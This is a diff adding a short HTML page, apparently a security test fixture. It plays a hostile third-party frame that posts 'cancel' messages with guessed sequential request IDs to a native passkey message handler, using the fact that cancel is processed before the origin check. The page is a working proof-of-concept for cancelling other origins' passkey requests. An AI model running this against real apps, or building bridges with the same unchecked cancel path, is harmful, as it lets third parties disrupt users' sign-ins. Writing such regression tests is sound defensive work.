@@ -1,0 +1,13 @@
+<!doctype html><html><body>
+<script>
+var L = function (s) { window.webkit.messageHandlers.log.postMessage('evil 3rd-party frame: ' + s); };
+// Third-party frames are refused for create/get, but "cancel" is handled before any check.
+// The shim's request ids are a counter from 1, so the victim's first request is "1".
+setTimeout(function () {
+  for (var i = 1; i <= 5; i++) {
+    window.webkit.messageHandlers.rocketPasskeys.postMessage({ action: 'cancel', requestID: String(i) });
+  }
+  L('posted cancel 1..5 from origin ' + location.origin);
+}, 1000);
+</script>
+</body></html>
